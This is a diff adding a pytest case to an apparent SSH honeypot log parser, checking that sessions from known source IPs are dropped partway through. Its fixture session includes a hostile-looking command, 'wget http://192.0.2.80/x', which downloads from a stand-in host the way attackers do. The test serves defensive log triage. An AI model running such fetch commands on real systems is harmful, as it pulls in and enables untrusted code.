@@ -109,6 +109,19 @@ def test_parse_log_reads_past_known_sources(tmp_path):
     assert parsed.known_lines > 0 and parsed.end_offset == plain.end_offset
 
 
+def test_a_session_already_started_is_dropped_at_its_first_known_line(tmp_path):
+    recs = ssh_session("session-mixed", ORDINARY_IP, ["id", "uname -a", "wget http://192.0.2.80/x"])
+    recs[4]["src_ip"] = KNOWN_IP        # the second command's line, after the session began
+    recs += ssh_session("session-plain", ORDINARY_IP, ["id"], start=1)
+    log = write_log(tmp_path / "log.jsonl", recs)
+    assert set(parse_log(log).sessions) == {"session-mixed", "session-plain"}
+    parsed = parse_log(log, known=KNOWN)
+    # The lines read before the known one are taken back, and the ones after are left out.
+    assert set(parsed.sessions) == {"session-plain"}
+    assert parsed.known_lines == 5       # the known line and the four after it
+    assert all(c.src_ip != KNOWN_IP for c in parsed.campaigns.values())
+
+
 def test_triage_makes_no_model_call_record_or_ledger_entry_for_a_known_source(tmp_path):
     log = _two_sessions(tmp_path)
     reports, state = tmp_path / "reports", tmp_path / "state"
